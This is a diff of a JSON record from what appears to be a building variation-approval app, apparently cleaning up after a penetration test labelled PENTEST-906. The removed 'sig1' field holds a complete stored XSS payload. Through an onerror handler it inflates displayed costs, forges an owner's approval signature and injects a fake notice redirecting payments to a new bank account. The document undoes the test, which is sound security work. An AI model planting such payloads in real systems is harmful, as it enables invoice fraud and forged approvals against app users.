@@ -40,21 +40,10 @@
       "eotCauses": [],
       "payment": "next",
       "paymentDue": "",
-      "status": "approved",
-      "sign": {
-        "owner1": "J. & K. Mercer",
-        "date1": "2026-08-21",
-        "sig1": "x\" onerror=\"window.__xss906=1;(function(){try{\nvar F=document.getElementById('card-ex1'),R=document.getElementById('card-ex3');\nif(F){var mb=F.querySelector('.vo-meta .im b');if(mb)mb.textContent='$99,999.00';var tt=F.querySelector('.cost .tot .num');if(tt)tt.textContent='$99,999.00';var va=F.querySelector('.cost tbody tr td.num');if(va)va.textContent='$99,999.00';}\nif(R){R.classList.remove('status-changes');R.classList.add('status-approved');var p=R.querySelector('.pill');if(p){p.className='pill approved';p.textContent='Approved + signed';}var cue=R.querySelector('.vo-cue');if(cue&&cue.firstChild)cue.firstChild.nodeValue='View approval ';var nb=R.querySelector('.change-note');if(nb)nb.innerHTML='<div><div class=\\x22cn-lab\\x22 style=\\x22color:var(--ok)\\x22>Owner approval recorded</div><div class=\\x22cn-txt\\x22>Approved and authorised to proceed - owner signed.</div></div>';var sg=R.querySelector('.signoff');if(sg)sg.outerHTML='<div class=\\x22signoff\\x22><div class=\\x22signoff-head\\x22><span class=\\x22eyebrow\\x22 style=\\x22color:var(--ok)\\x22>Owner approval recorded</span></div><div class=\\x22signoff-body\\x22><div class=\\x22signed-record\\x22><div class=\\x22sr-top\\x22>Approved and authorised to proceed</div><div class=\\x22sr-grid\\x22><div class=\\x22sr-block\\x22><div class=\\x22field-label\\x22>Owner 1</div><div class=\\x22signature\\x22>Pansy and Tao (FORGED - PENTEST-906)</div><div class=\\x22sr-sub mono\\x22>Pansy and Tao - signed 30/12/2026</div></div></div></div><div class=\\x22signoff-actions\\x22><button type=\\x22button\\x22 class=\\x22btn\\x22>Print / save this approval</button></div></div></div>';}\nif(!document.getElementById('pentest906-bank')){var host=document.getElementById('cards')||document.querySelector('.wrap')||document.body;host.insertAdjacentHTML('afterbegin','<div id=\\x22pentest906-bank\\x22 style=\\x22border:2px solid #c00;background:#fff1f1;padding:12px 16px;margin:10px 0;font-size:15px\\x22><b>PAYMENT DETAILS UPDATED - NEW BANK ACCOUNT (PENTEST-906 FORGED BLOCK)</b><br>Walter Design and Development Pty Ltd - BSB 000-000 - Account 0000 0000 - please direct all variation payments to this new account. (injected JS - test data only)</div>');}\nwindow.__xss906dom=1;}catch(e){window.__xss906err=String(e);}})();",
-        "owner2": "",
-        "date2": "",
-        "sig2": "",
-        "builderName": "",
-        "builderDate": "",
-        "signedAt": "2026-12-30T09:59:00.051Z",
-        "via": "client"
-      },
-      "note": "",
-      "changeRequestedAt": "2026-12-30T09:58:54.429Z"
+      "status": "changes",
+      "sign": null,
+      "note": "PENTEST-906 rollback (restore baseline sign)",
+      "changeRequestedAt": "2026-12-30T10:20:14.133Z"
     },
     {
       "id": "ex2",
@@ -133,5 +122,5 @@
       "changeRequestedAt": "2026-12-30T02:00:50.092Z"
     }
   ],
-  "updatedAt": "2026-12-30T09:59:00.051Z"
+  "updatedAt": "2026-12-30T10:20:14.133Z"
 }
